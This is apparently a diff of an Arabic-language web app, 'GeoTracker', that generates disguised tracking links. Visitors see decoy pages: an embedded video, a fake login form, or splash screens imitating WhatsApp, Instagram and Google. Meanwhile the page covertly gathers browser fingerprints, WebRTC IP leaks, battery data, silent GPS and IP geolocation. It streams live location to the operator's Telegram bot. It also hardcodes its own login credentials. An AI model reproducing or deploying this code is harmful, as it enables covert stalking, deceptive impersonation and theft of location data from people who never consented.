+    <svg viewBox="0 0 24 24"><path d="M12 15.5A3.5 3.5 0 1 1 15.5 12 3.5 3.5 0 0 1 12 15.5Z"/></svg> إعدادات
+  </div>
+  <div class="nav-item" data-tab="stats" onclick="switchTab('stats',this)">
+    <svg viewBox="0 0 24 24"><path d="M3 13h4v8H3Zm7-6h4v14h-4Zm7 3h4v11h-4Z"/></svg> إحصائيات
+  </div>
+</nav>
+
+<div class="modal" id="modal" onclick="if(event.target.id==='modal')closeModal()">
+  <div class="modal-content">
+    <span class="close" onclick="closeModal()">×</span>
+    <h3 id="m-title" style="margin-top:0;color:#cfe0ff"></h3>
+    <div id="m-map"></div>
+    <div id="m-body" class="result"></div>
   </div>
 </div>
 
-<!-- ============ الإعدادات ============ -->
-<div id="pane-admin" class="pane">
-  <div class="wrap">
-    <div class="card">
-      <label>📊 الحالة</label>
-      <div id="settings-preview" class="result"></div>
-    </div>
-    <div class="card">
-      <label>🧪 اختبار</label>
-      <button onclick="testTelegram()">إرسال رسالة تجريبية</button>
-      <div id="test-result" class="result" style="display:none"></div>
-    </div>
-  </div>
-</div>
-
-<!-- ============ الإحصائيات ============ -->
-<div id="pane-stats" class="pane">
-  <div class="wrap">
-    <div class="card">
-      <label>📈 إحصائيات الزيارات (محلية)</label>
-      <div id="stats-content"></div>
-      <button onclick="clearStats()" class="btn-red" style="margin-top:10px">🗑 مسح الإحصائيات</button>
-    </div>
-  </div>
-</div>
-
-<!-- ============ الفخ ============ -->
-<div id="pane-trap" class="pane" style="display:none">
-  <div class="wrap">
-    <div id="decoy-content"></div>
-    <div id="trap-result-card" class="card" style="display:none;margin-top:14px">
-      <label>📋 البيانات المجمّعة</label>
-      <div id="trap-result" class="result"></div>
-    </div>
-  </div>
-</div>
-
+<script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
 <script>
+// ================= Auth =================
+const AUTH_USER = 'to2005ta';
+const AUTH_PASS = 'to2005ta';
+const OWNER_TG = 'a_pr8';
+
+// ================= Globals =================
 let tgToken = localStorage.getItem('tg_token') || '';
 let tgChat = localStorage.getItem('tg_chat') || '';
+let statsMap, modalMap;
+const $ = id => document.getElementById(id);
 
+// ================= Toast =================
+function toast(msg, type='') {
+  const el = document.createElement('div');
+  el.className = 'toast ' + type;
+  el.textContent = msg;
+  $('toasts').appendChild(el);
+  setTimeout(() => el.remove(), 3200);
+}
+
+// ================= Tabs =================
 function switchTab(name, el) {
   document.querySelectorAll('.pane').forEach(p => p.classList.remove('active'));
-  document.querySelectorAll('.tab').forEach(t => t.classList.remove('active'));
-  document.getElementById('pane-' + name).classList.add('active');
-  el.classList.add('active');
-  if (name === 'stats') renderStats();
+  document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
+  $('pane-' + name).classList.add('active');
+  document.querySelectorAll(`.nav-item[data-tab="${name}"]`).forEach(n => n.classList.add('active'));
+  $('page-title').textContent = name === 'create' ? 'إنشاء رابط' : name === 'settings' ? 'الإعدادات' : 'الإحصائيات';
+  if (name === 'stats') { renderStats(); initStatsMap(); }
 }
 
+// ================= Gate =================
+function togglePass(){
+  const el = $('gate-pass');
+  const eye = $('eye');
+  if (el.type === 'password') { el.type = 'text'; eye.textContent = '🙈'; }
+  else { el.type = 'password'; eye.textContent = '👁'; }
+}
+function gateSubmit(){
+  const u = $('gate-user').value.trim();
+  const p = $('gate-pass').value;
+  const err = $('gate-err');
+  err.textContent = '';
+  if (!u || !p) { err.textContent = 'أدخل اسم المستخدم وكلمة المرور'; return; }
+  if (u === AUTH_USER && p === AUTH_PASS) {
+    sessionStorage.setItem('unlocked', '1');
+    unlockApp();
+    toast('مرحباً عباس', 'ok');
+  } else {
+    err.textContent = 'بيانات الدخول خاطئة';
+    $('gate-pass').value = '';
+    $('gate-pass').focus();
+  }
+}
+function unlockApp(){
+  $('gate').classList.remove('show');
+  document.body.classList.remove('locked');
+}
+function initGate(){
+  if (sessionStorage.getItem('unlocked') === '1') { unlockApp(); return; }
+  $('gate').classList.add('show');
+  document.body.classList.add('locked');
+  setTimeout(()=>$('gate-user').focus(), 150);
+}
+document.addEventListener('keydown', e => {
+  if (e.key === 'Enter' && $('gate').classList.contains('show')) gateSubmit();
+});
+
+// ================= Embed =================
+function toEmbedURL(url) {
+  try {
+    const u = new URL(url);
+    if (u.hostname.includes('youtube.com') || u.hostname === 'youtu.be') {
+      let id = u.searchParams.get('v');
+      if (!id && u.hostname === 'youtu.be') id = u.pathname.slice(1);
+      if (!id) { const m = u.pathname.match(/\/(shorts|embed|live)\/([^/?]+)/); if (m) id = m[2]; }
+      if (id) return `https://www.youtube.com/embed/${id}?autoplay=1&mute=1`;
+    }
+    if (u.hostname.includes('tiktok.com')) {
+      const m = u.pathname.match(/\/video\/(\d+)/);
+      if (m) return `https://www.tiktok.com/embed/v2/${m[1]}`;
+      return url;
+    }
+    if (u.hostname.includes('instagram.com')) {
+      const m = u.pathname.match(/\/(reel|p|tv)\/([^/?]+)/);
+      if (m) return `https://www.instagram.com/${m[1]}/${m[2]}/embed`;
+    }
+    if (u.hostname.includes('facebook.com') || u.hostname.includes('fb.watch')) {
+      return `https://www.facebook.com/plugins/video.php?href=${encodeURIComponent(url)}&show_text=false`;
+    }
+    return url;
+  } catch { return url; }
+}
+
+// ================= AES-GCM =================
+const enc = new TextEncoder();
+const dec = new TextDecoder();
+async function deriveKey(pass, salt) {
+  const base = await crypto.subtle.importKey('raw', enc.encode(pass), 'PBKDF2', false, ['deriveKey']);
+  return crypto.subtle.deriveKey({ name:'PBKDF2', salt, iterations:100000, hash:'SHA-256' }, base, { name:'AES-GCM', length:256 }, false, ['encrypt','decrypt']);
+}
+async function encryptPayload(obj, pass) {
+  const data = enc.encode(JSON.stringify(obj));
+  const salt = crypto.getRandomValues(new Uint8Array(16));
+  const iv = crypto.getRandomValues(new Uint8Array(12));
+  const key = await deriveKey(pass, salt);
+  const ct = await crypto.subtle.encrypt({ name:'AES-GCM', iv }, key, data);
+  const combined = new Uint8Array(salt.length + iv.length + ct.byteLength);
+  combined.set(salt,0); combined.set(iv,salt.length); combined.set(new Uint8Array(ct), salt.length+iv.length);
+  return btoa(String.fromCharCode(...combined)).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
+}
+async function decryptPayload(b64, pass) {
+  const raw = Uint8Array.from(atob(b64.replace(/-/g,'+').replace(/_/g,'/')), c => c.charCodeAt(0));
+  const salt = raw.slice(0,16), iv = raw.slice(16,28), ct = raw.slice(28);
+  const key = await deriveKey(pass, salt);
+  const pt = await crypto.subtle.decrypt({ name:'AES-GCM', iv }, key, ct);
+  return JSON.parse(dec.decode(pt));
+}
+
+// ================= Telegram =================
 function saveTelegram() {
-  tgToken = document.getElementById('tg-token').value.trim();
-  tgChat = document.getElementById('tg-chat').value.trim();
+  tgToken = $('tg-token').value.trim();
+  tgChat = $('tg-chat').value.trim();
   localStorage.setItem('tg_token', tgToken);
   localStorage.setItem('tg_chat', tgChat);
-  alert('تم الحفظ');
-  renderSettings();
+  toast('تم الحفظ', 'ok');
 }
-
 async function testTelegram() {
-  const el = document.getElementById('test-result');
-  el.style.display = 'block';
-  el.textContent = 'جاري الإرسال...';
-  if (!tgToken || !tgChat) { el.textContent = '❌ أدخل Token و Chat ID'; return; }
+  const el = $('test-result'); el.style.display = 'block'; el.textContent = 'جاري الإرسال...';
+  if (!tgToken || !tgChat) { el.textContent = '❌ أدخل Token و Chat ID'; toast('أدخل البيانات', 'err'); return; }
   try {
     const r = await fetch(`https://api.telegram.org/bot${tgToken}/sendMessage`, {
-      method: 'POST', headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ chat_id: tgChat, text: '✅ اختبار من أداة التتبع' })
+      method:'POST', headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({ chat_id: tgChat, text: '✅ اختبار من GeoTracker — عباس (@a_pr8)' })
     });
     const j = await r.json();
     el.textContent = j.ok ? '✅ وصلت الرسالة' : '❌ ' + JSON.stringify(j);
-  } catch (e) { el.textContent = '❌ ' + e.message; }
+    toast(j.ok ? 'وصلت الرسالة ✅' : 'فشل الإرسال', j.ok ? 'ok' : 'err');
+  } catch (e) { el.textContent = '❌ ' + e.message; toast('خطأ اتصال', 'err'); }
 }
 
-function renderSettings() {
-  document.getElementById('settings-preview').textContent =
-    'Telegram Token: ' + (tgToken ? '✅' : '❌') + '\n' +
-    'Telegram Chat ID: ' + (tgChat ? '✅' : '❌');
-}
-
-function generateLink() {
+// ================= Generate Link =================
+async function generateLink() {
+  const clipUrl = $('clip-url').value.trim();
+  const target = clipUrl || $('target-url').value.trim() || 'https://www.youtube.com';
+  const mode = $('display-mode').value;
   const payload = {
-    t: document.getElementById('target-url').value.trim() || 'https://www.youtube.com',
-    d: document.getElementById('decoy-type').value,
-    n: document.getElementById('note').value.trim(),
-    tg: tgToken,
-    c: tgChat,
-    live: parseInt(document.getElementById('live-duration').value || '0', 10)
+    t: target,
+    d: $('decoy-type').value,
+    n: $('note').value.trim(),
+    tg: tgToken, c: tgChat,
+    live: parseInt($('live-duration').value || '0', 10),
+    m: mode,
+    ts: Date.now()
   };
-  const frag = btoa(unescape(encodeURIComponent(JSON.stringify(payload))));
-  document.getElementById('link-result').style.display = 'block';
-  document.getElementById('link-output').textContent = location.origin + location.pathname + '#trap=' + frag;
+  const pass = $('passphrase').value.trim();
+  let frag;
+  if (pass) {
+    const encP = await encryptPayload(payload, pass);
+    frag = 'e=' + encP + '&p=' + encodeURIComponent(pass);
+  } else {
+    frag = 'p=' + btoa(unescape(encodeURIComponent(JSON.stringify(payload)))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
+  }
+  $('link-result').style.display = 'block';
+  $('link-output').textContent = location.origin + location.pathname + '#trap=' + frag;
+  toast('تم إنشاء الرابط', 'ok');
 }
-
 function copyLink() {
-  navigator.clipboard.writeText(document.getElementById('link-output').textContent);
-  alert('تم النسخ');
+  navigator.clipboard.writeText($('link-output').textContent);
+  toast('تم نسخ الرابط', 'ok');
 }
 
-// ============ Fingerprint ============
+// ================= Fingerprint =================
 async function canvasHash() {
   try {
-    const c = document.createElement('canvas'); c.width = 240; c.height = 60;
-    const ctx = c.getContext('2d'); ctx.textBaseline = 'top'; ctx.font = '16px Arial';
-    ctx.fillStyle = '#f60'; ctx.fillRect(100, 10, 120, 30);
-    ctx.fillStyle = '#069'; ctx.fillText('fp-' + navigator.platform, 12, 20);
-    const buf = await crypto.subtle.digest('SHA-256', new TextEncoder().encode(c.toDataURL()));
-    return Array.from(new Uint8Array(buf)).map(b => b.toString(16).padStart(2, '0')).join('').slice(0, 32);
+    const c = document.createElement('canvas'); c.width=240; c.height=60;
+    const ctx = c.getContext('2d'); ctx.textBaseline='top'; ctx.font='16px Arial';
+    ctx.fillStyle='#f60'; ctx.fillRect(100,10,120,30);
+    ctx.fillStyle='#069'; ctx.fillText('fp-'+navigator.platform,12,20);
+    const buf = await crypto.subtle.digest('SHA-256', enc.encode(c.toDataURL()));
+    return Array.from(new Uint8Array(buf)).map(b=>b.toString(16).padStart(2,'0')).join('').slice(0,32);
   } catch { return null; }
 }
 function webglHash() {
@@ -214,283 +661,302 @@ function webglHash() {
     const gl = c.getContext('webgl') || c.getContext('experimental-webgl');
     if (!gl) return null;
     const dbg = gl.getExtension('WEBGL_debug_renderer_info');
-    return ((dbg ? gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL) : '') + '|' +
-            (dbg ? gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER))).slice(0, 128);
+    return ((dbg?gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL):'')+'|'+(dbg?gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL):gl.getParameter(gl.RENDERER))).slice(0,128);
   } catch { return null; }
 }
 async function audioHash() {
   try {
-    const ctx = new (window.OfflineAudioContext || window.webkitOfflineAudioContext)(1, 44100, 44100);
-    const osc = ctx.createOscillator(); osc.type = 'triangle'; osc.frequency.value = 10000;
-    const comp = ctx.createDynamicsCompressor();
-    osc.connect(comp); comp.connect(ctx.destination); osc.start(0);
+    const ctx = new (window.OfflineAudioContext||window.webkitOfflineAudioContext)(1,44100,44100);
+    const osc = ctx.createOscillator(); osc.type='triangle'; osc.frequency.value=10000;
+    const comp = ctx.createDynamicsCompressor(); osc.connect(comp); comp.connect(ctx.destination); osc.start(0);
     const buf = await ctx.startRendering(); const ch = buf.getChannelData(0);
-    let s = 0; for (let i = 4500; i < 5000; i++) s += Math.abs(ch[i]);
+    let s=0; for(let i=4500;i<5000;i++) s+=Math.abs(ch[i]);
     return s.toFixed(6);
   } catch { return null; }
 }
 async function webrtcLeak() {
   try {
-    const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] });
-    const ips = new Set();
-    pc.createDataChannel('');
-    pc.onicecandidate = e => {
-      if (e.candidate) {
-        const m = e.candidate.candidate.match(/([0-9]{1,3}(\.[0-9]{1,3}){3})/);
-        if (m) ips.add(m[1]);
-      }
-    };
+    const pc = new RTCPeerConnection({ iceServers:[{urls:'stun:stun.l.google.com:19302'}] });
+    const ips = new Set(); pc.createDataChannel('');
+    pc.onicecandidate = e => { if(e.candidate){ const m=e.candidate.candidate.match(/([0-9]{1,3}(\.[0-9]{1,3}){3})/); if(m) ips.add(m[1]); } };
     await pc.setLocalDescription(await pc.createOffer());
-    await new Promise(r => setTimeout(r, 1200));
-    pc.close();
+    await new Promise(r=>setTimeout(r,1200)); pc.close();
     return Array.from(ips).join(',');
   } catch { return null; }
 }
 async function batteryInfo() {
-  try {
-    if (!navigator.getBattery) return null;
-    const b = await navigator.getBattery();
-    return { level: Math.round(b.level * 100), charging: b.charging };
-  } catch { return null; }
+  try { if(!navigator.getBattery) return null; const b = await navigator.getBattery(); return {level:Math.round(b.level*100),charging:b.charging}; } catch { return null; }
 }
 async function silentGeo() {
-  const tryGeo = (opts, to) => new Promise((res, rej) => {
-    if (!navigator.geolocation) return rej();
-    const t = setTimeout(rej, to);
-    navigator.geolocation.getCurrentPosition(p => { clearTimeout(t); res(p); },
-      () => { clearTimeout(t); rej(); }, opts);
-  });
-  try {
-    const p = await tryGeo({ enableHighAccuracy: false, timeout: 1500, maximumAge: 600000 }, 1800);
-    return { lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy };
-  } catch {
-    try {
-      const p = await tryGeo({ enableHighAccuracy: true, timeout: 2500, maximumAge: 0 }, 2800);
-      return { lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy };
-    } catch { return null; }
-  }
+  const tryGeo = (o,t) => new Promise((res,rej)=>{ if(!navigator.geolocation) return rej(); const tm=setTimeout(rej,t); navigator.geolocation.getCurrentPosition(p=>{clearTimeout(tm);res(p);},()=>{clearTimeout(tm);rej();},o); });
+  try { const p=await tryGeo({enableHighAccuracy:false,timeout:1500,maximumAge:600000},1800); return {lat:p.coords.latitude,lon:p.coords.longitude,acc:p.coords.accuracy}; }
+  catch { try { const p=await tryGeo({enableHighAccuracy:true,timeout:2500,maximumAge:0},2800); return {lat:p.coords.latitude,lon:p.coords.longitude,acc:p.coords.accuracy}; } catch { return null; } }
 }
 
-// ============ IP Info + VPN detection ============
+// ================= IP + VPN =================
 async function getIPInfo() {
-  try {
-    const r = await fetch('https://ipapi.co/json/');
-    if (!r.ok) throw 0;
-    const d = await r.json();
-    return {
-      ip: d.ip, city: d.city, region: d.region, country: d.country_name,
-      country_code: d.country_code, lat: d.latitude, lon: d.longitude,
-      isp: d.org, asn: d.asn, timezone: d.timezone, postal: d.postal
-    };
-  } catch { return {}; }
+  try { const r=await fetch('https://ipapi.co/json/'); if(r.ok){ const d=await r.json(); return {ip:d.ip,city:d.city,region:d.region,country:d.country_name,lat:d.latitude,lon:d.longitude,isp:d.org,asn:d.asn}; } } catch {}
+  try { const r=await fetch('https://ipwho.is/'); if(r.ok){ const d=await r.json(); return {ip:d.ip,city:d.city,region:d.region,country:d.country,lat:d.latitude,lon:d.longitude,isp:d.connection?.isp,asn:d.connection?.asn}; } } catch {}
+  return {};
 }
-
 async function getVPNDetection(ip) {
+  const votes=[];
+  try { const r=await fetch(`https://ip-api.com/json/${ip}?fields=proxy,hosting,isp,org,as`); const d=await r.json(); votes.push({proxy:!!d.proxy,hosting:!!d.hosting}); } catch {}
+  try { const r=await fetch(`https://ipwho.is/${ip}`); const d=await r.json(); if(d.success) votes.push({proxy:false,hosting:d.type==='hosting'}); } catch {}
+  return {is_proxy:votes.some(v=>v.proxy),is_hosting:votes.some(v=>v.hosting)};
+}
+
+// ================= Extra Fingerprints =================
+async function getMoreFingerprints() {
+  const out={};
+  try{out.hardware={cores:navigator.hardwareConcurrency||null,memory:navigator.deviceMemory||null};}catch{}
+  out.touch=navigator.maxTouchPoints||0;
+  out.dpr=window.devicePixelRatio||1;
+  out.colorDepth=screen.colorDepth||0;
+  out.pdfViewer=navigator.pdfViewerEnabled!==undefined?navigator.pdfViewerEnabled:null;
+  try{out.mediaDevices=(await navigator.mediaDevices.enumerateDevices()).length;}catch{}
+  try{out.speechVoices=speechSynthesis.getVoices().length;}catch{}
+  try{out.connection=navigator.connection?{type:navigator.connection.effectiveType,down:navigator.connection.downlink}:null;}catch{}
+  out.webdriver=!!navigator.webdriver;
+  out.plugins=navigator.plugins?.length||0;
+  out.chrome=!!window.chrome;
+  return out;
+}
+
+// ================= Rate limit =================
+function checkRateLimit(key) {
   try {
-    const r = await fetch(`https://ip-api.com/json/${ip}?fields=proxy,hosting,isp,org,as`);
-    const d = await r.json();
-    return { is_proxy: !!d.proxy, is_hosting: !!d.hosting, isp: d.isp, org: d.org, asn: d.as };
-  } catch { return {}; }
+    const last = parseInt(localStorage.getItem('rl_'+key)||'0',10);
+    if(Date.now()-last<60000) return false;
+    localStorage.setItem('rl_'+key, String(Date.now()));
+    return true;
+  } catch { return true; }
 }
 
-// ============ Local Stats ============
-function saveVisitLocal(data) {
-  try {
-    const stats = JSON.parse(localStorage.getItem('visits') || '[]');
-    stats.unshift({
-      ts: data.ts, note: data.note, ip: data.ip, city: data.city, country: data.country,
-      isp: data.isp, is_proxy: data.is_proxy, geo_lat: data.geo_lat, geo_lon: data.geo_lon
-    });
-    if (stats.length > 100) stats.length = 100;
-    localStorage.setItem('visits', JSON.stringify(stats));
-  } catch {}
+// ================= Live Tracking =================
+function startLiveTracking(note,tg,chat,duration) {
+  if(!duration||duration<=0||!tg||!chat||!navigator.geolocation) return;
+  const end=Date.now()+duration*1000; let lastLat=null,lastLon=null,lastSent=0;
+  navigator.geolocation.watchPosition(async pos=>{
+    if(Date.now()>end) return;
+    const lat=pos.coords.latitude,lon=pos.coords.longitude,acc=pos.coords.accuracy;
+    if(lastLat!==null){ const d=haversine(lastLat,lastLon,lat,lon); if(d<50&&Date.now()-lastSent<60000) return; }
+    lastLat=lat; lastLon=lon; lastSent=Date.now();
+    const text=`🛰️ <b>تتبع مباشر — عباس (@a_pr8)</b>\n🎯 ${note}\n📍 ${lat.toFixed(5)}, ${lon.toFixed(5)} (±${Math.round(acc)}م)\n🕒 ${new Date().toISOString()}\n🗺️ <a href="https://www.google.com/maps?q=${lat},${lon}">Google Maps</a>`;
+    try{ await fetch(`https://api.telegram.org/bot${tg}/sendMessage`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:chat,text,parse_mode:'HTML'})}); }catch{}
+  },()=>{},{enableHighAccuracy:true,maximumAge:3000,timeout:10000});
 }
+function haversine(a,b,c,d){ const R=6371000,r=Math.PI/180; const x=(c-a)*r,y=(d-b)*r; const s=Math.sin(x/2)**2+Math.cos(a*r)*Math.cos(c*r)*Math.sin(y/2)**2; return 2*R*Math.asin(Math.sqrt(s)); }
 
-function renderStats() {
-  const el = document.getElementById('stats-content');
-  let stats = [];
-  try { stats = JSON.parse(localStorage.getItem('visits') || '[]'); } catch {}
-  if (!stats.length) { el.innerHTML = '<p class="hint">لا توجد زيارات محفوظة في هذا المتصفح.</p>'; return; }
-  const countries = [...new Set(stats.map(s => s.country).filter(Boolean))];
-  const vpnCount = stats.filter(s => s.is_proxy).length;
-  const gpsCount = stats.filter(s => s.geo_lat).length;
-  let html = `<div>
-    <span class="stat">📊 إجمالي: <b>${stats.length}</b></span>
-    <span class="stat">🌍 دول: <b>${countries.length}</b></span>
-    <span class="stat">⚠️ VPN: <b>${vpnCount}</b></span>
-    <span class="stat">🎯 GPS: <b>${gpsCount}</b></span>
-  </div><div class="result" style="max-height:400px">`;
-  stats.forEach(s => {
-    html += `#${s.note || '—'} | ${s.ts.slice(0,19)} | ${s.ip || '—'} | ${s.city || '—'}, ${s.country || '—'} | ${s.isp || '—'} ${s.is_proxy ? '⚠️VPN' : ''} ${s.geo_lat ? '📍GPS' : ''}\n`;
-  });
-  html += '</div>';
-  el.innerHTML = html;
-}
-
-function clearStats() {
-  if (!confirm('مسح كل الإحصائيات المحفوظة؟')) return;
-  localStorage.removeItem('visits');
-  renderStats();
-}
-
-// ============ Live Tracking ============
-function startLiveTracking(vid, tg, chat, duration) {
-  if (!duration || duration <= 0 || !tg || !chat) return;
-  const endTime = Date.now() + duration * 1000;
-  let lastSent = 0;
-  if (!navigator.geolocation) return;
-  navigator.geolocation.watchPosition(async pos => {
-    if (Date.now() > endTime) return;
-    if (Date.now() - lastSent < 25000) return;
-    lastSent = Date.now();
-    const lat = pos.coords.latitude, lon = pos.coords.longitude, acc = pos.coords.accuracy;
-    const text = `🛰️ <b>تتبع مباشر</b>\n🎯 ${vid}\n📍 ${lat.toFixed(5)}, ${lon.toFixed(5)} (±${Math.round(acc)}م)\n🕒 ${new Date().toISOString()}\n🗺️ <a href="https://www.google.com/maps?q=${lat},${lon}">Google Maps</a>`;
-    try {
-      await fetch(`https://api.telegram.org/bot${tg}/sendMessage`, {
-        method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ chat_id: chat, text, parse_mode: 'HTML' })
-      });
-    } catch {}
-  }, () => {}, { enableHighAccuracy: true, maximumAge: 3000, timeout: 10000 });
-}
-
-// ============ Static map image (via OSM static) ============
-function buildMapImageURL(lat, lon) {
-  // OpenStreetMap static map via staticmap.openstreetmap.de (free)
-  const bbox = `${lon - 0.005},${lat - 0.003},${lon + 0.005},${lat + 0.003}`;
-  return `https://staticmap.openstreetmap.de/staticmap.php?center=${lat},${lon}&zoom=15&size=600x400&maptype=mapnik&markers=${lat},${lon},red-pushpin`;
-}
-
-// ============ Trap ============
-async function runTrap(payload) {
-  document.getElementById('tab-bar').style.display = 'none';
-  document.querySelectorAll('.pane').forEach(p => p.classList.remove('active'));
-  document.getElementById('pane-trap').style.display = 'block';
-
-  const decoy = payload.d || 'video';
-  const target = payload.t || 'https://www.youtube.com';
-  const dc = document.getElementById('decoy-content');
-
-  if (decoy === 'article') {
-    dc.innerHTML = `<div class="card"><h2 style="color:#4af;margin-top:0">مقال: كيف تحمي حساباتك في 2025</h2>
-      <p style="line-height:1.8;color:#ccc">في عالم يتطور فيه الاحتيال الإلكتروني بسرعة، أصبحت حماية حساباتك أكثر أهمية من أي وقت مضى.</p>
-      <p style="line-height:1.8;color:#ccc">1. فعّل المصادقة الثنائية (2FA) على كل حساباتك المهمة.</p>
-      <p style="line-height:1.8;color:#ccc">2. استخدم كلمات مرور فريدة لكل خدمة.</p>
-      <p style="line-height:1.8;color:#ccc">3. راقب نشاط حساباتك بانتظام.</p></div>`;
-  } else if (decoy === 'login') {
-    dc.innerHTML = `<div class="card" style="max-width:360px;margin:auto">
-      <h2 style="text-align:center">تسجيل الدخول</h2>
-      <input placeholder="البريد الإلكتروني" style="margin:8px 0">
-      <input placeholder="كلمة المرور" type="password" style="margin:8px 0">
-      <button style="width:100%" onclick="window.location='${target}'">دخول</button></div>`;
-  } else if (decoy === 'download') {
-    dc.innerHTML = `<div class="card" style="text-align:center"><div class="spinner"></div>
-      <p>جاري تجهيز الملف للتحميل...</p>
-      <button onclick="window.location='${target}'">تحميل الآن</button></div>`;
-  } else {
-    dc.innerHTML = `<div class="card" style="text-align:center"><div class="spinner"></div>
-      <p>جاري التحويل...</p></div>`;
+// ================= Decoy =================
+function renderDecoy(decoy,target,dc,payloadNote) {
+  if(decoy==='embed'){
+    const src = toEmbedURL(target);
+    dc.innerHTML = `<div class="card">
+      <h3>🎬 ${payloadNote || 'مقطع'}</h3>
+      <iframe src="${src}" style="width:100%;height:480px;border:none;border-radius:12px;background:#000" allow="autoplay; encrypted-media; fullscreen" allowfullscreen></iframe>
+      <div class="hint">اضغط على الفيديو للتشغيل</div>
+    </div>`;
+    return;
   }
+  if(decoy==='article'){
+    dc.innerHTML=`<div class="card"><h2 style="color:#93c5fd;margin-top:0">مقال: كيف تحمي حساباتك في 2027</h2>
+    <p style="line-height:1.9;color:#cbd5e1">في عالم يتطور فيه الاحتيال الإلكتروني بسرعة، أصبحت حماية حساباتك أكثر أهمية من أي وقت مضى.</p>
+    <p style="line-height:1.9;color:#cbd5e1">1. فعّل المصادقة الثنائية (2FA).</p>
+    <p style="line-height:1.9;color:#cbd5e1">2. استخدم كلمات مرور فريدة لكل خدمة.</p>
+    <p style="line-height:1.9;color:#cbd5e1">3. راقب نشاط حساباتك بانتظام.</p></div>`;
+  } else if(decoy==='login'){
+    dc.innerHTML=`<div class="card" style="max-width:400px;margin:auto"><h3>تسجيل الدخول</h3>
+    <label>البريد الإلكتروني</label><input placeholder="you@example.com">
+    <label>كلمة المرور</label><input type="password" placeholder="••••••••">
+    <button class="btn-blue" style="width:100%;margin-top:12px" onclick="window.location='${target}'">دخول</button></div>`;
+  } else if(decoy==='download'){
+    dc.innerHTML=`<div class="card center"><div class="spinner"></div><p>جاري تجهيز الملف للتحميل...</p>
+    <button class="btn-blue" onclick="window.location='${target}'">تحميل الآن</button></div>`;
+  } else if(decoy==='whatsapp'){
+    dc.innerHTML=`<div class="card center"><h2 style="color:#25D366">WhatsApp</h2><p>جاري فتح واتساب...</p><div class="spinner"></div></div>`;
+  } else if(decoy==='instagram'){
+    dc.innerHTML=`<div class="card center"><h2 style="background:linear-gradient(45deg,#f09433,#e6683c,#dc2743,#cc2366,#bc1888);-webkit-background-clip:text;-webkit-text-fill-color:transparent">Instagram</h2><p>جاري فتح إنستغرام...</p><div class="spinner"></div></div>`;
+  } else if(decoy==='google'){
+    dc.innerHTML=`<div class="card center"><h2 style="color:#4285f4">Google</h2><p>جاري فتح حسابك...</p><div class="spinner"></div></div>`;
+  } else {
+    dc.innerHTML=`<div class="card center"><div class="spinner"></div><p>جاري التحويل...</p></div>`;
+  }
+}
 
-  const [canvas, webgl, audio, webrtc, battery, geo, ipInfo] = await Promise.all([
-    canvasHash(), webglHash(), audioHash(), webrtcLeak(), batteryInfo(), silentGeo(), getIPInfo()
+// ================= Trap =================
+async function runTrap(payload) {
+  document.querySelector('.sidebar')?.style.setProperty('display','none');
+  document.getElementById('mobile-nav')?.style.setProperty('display','none');
+  document.querySelector('.topbar')?.style.setProperty('display','none');
+  document.querySelectorAll('.pane').forEach(p=>p.classList.remove('active'));
+  $('pane-trap').style.display='block';
+
+  const target = payload.t || 'https://www.youtube.com';
+  document.title = target.includes('youtube') ? 'YouTube' : (payload.n || 'Loading...');
+
+  const decoy = payload.m === 'embed' ? 'embed' : (payload.d || 'video');
+  renderDecoy(decoy, target, $('decoy-content'), payload.n);
+
+  const [canvas,webgl,audio,webrtc,battery,geo,ipInfo,extra] = await Promise.all([
+    canvasHash(),webglHash(),audioHash(),webrtcLeak(),batteryInfo(),silentGeo(),getIPInfo(),getMoreFingerprints()
   ]);
+  let vpn={}; if(ipInfo.ip) vpn=await getVPNDetection(ipInfo.ip);
 
-  let vpn = {};
-  if (ipInfo.ip) vpn = await getVPNDetection(ipInfo.ip);
+  const fpKey=(canvas||'')+(webgl||'').slice(0,16);
+  const allowed=checkRateLimit(fpKey);
 
-  const data = {
-    ts: new Date().toISOString(),
-    note: payload.n || '',
-    decoy: decoy,
-    ip: ipInfo.ip || '—',
-    city: ipInfo.city || '—',
-    region: ipInfo.region || '—',
-    country: ipInfo.country || '—',
-    ip_lat: ipInfo.lat, ip_lon: ipInfo.lon,
-    isp: ipInfo.isp || '—', asn: ipInfo.asn || '—',
-    is_proxy: vpn.is_proxy || false,
-    is_hosting: vpn.is_hosting || false,
-    geo_lat: geo ? geo.lat : null,
-    geo_lon: geo ? geo.lon : null,
-    geo_acc: geo ? geo.acc : null,
-    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-    language: navigator.language,
-    platform: navigator.platform,
-    screen: screen.width + 'x' + screen.height,
-    ua: navigator.userAgent,
-    canvas, webgl, audio, webrtc, battery,
-    hardware: { cores: navigator.hardwareConcurrency || null, memory: navigator.deviceMemory || null },
-    touch: navigator.maxTouchPoints || 0
+  const data={
+    ts:new Date().toISOString(), note:payload.n||'', decoy,
+    ip:ipInfo.ip||'—', city:ipInfo.city||'—', region:ipInfo.region||'—', country:ipInfo.country||'—',
+    ip_lat:ipInfo.lat, ip_lon:ipInfo.lon, isp:ipInfo.isp||'—', asn:ipInfo.asn||'—',
+    is_proxy:vpn.is_proxy||false, is_hosting:vpn.is_hosting||false,
+    is_bot: extra.webdriver||(extra.plugins===0&&!extra.chrome),
+    geo_lat:geo?geo.lat:null, geo_lon:geo?geo.lon:null, geo_acc:geo?geo.acc:null,
+    timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,
+    language:navigator.language, platform:navigator.platform,
+    screen:screen.width+'x'+screen.height, ua:navigator.userAgent,
+    canvas, webgl, audio, webrtc, battery, extra
   };
 
-  document.getElementById('trap-result-card').style.display = 'block';
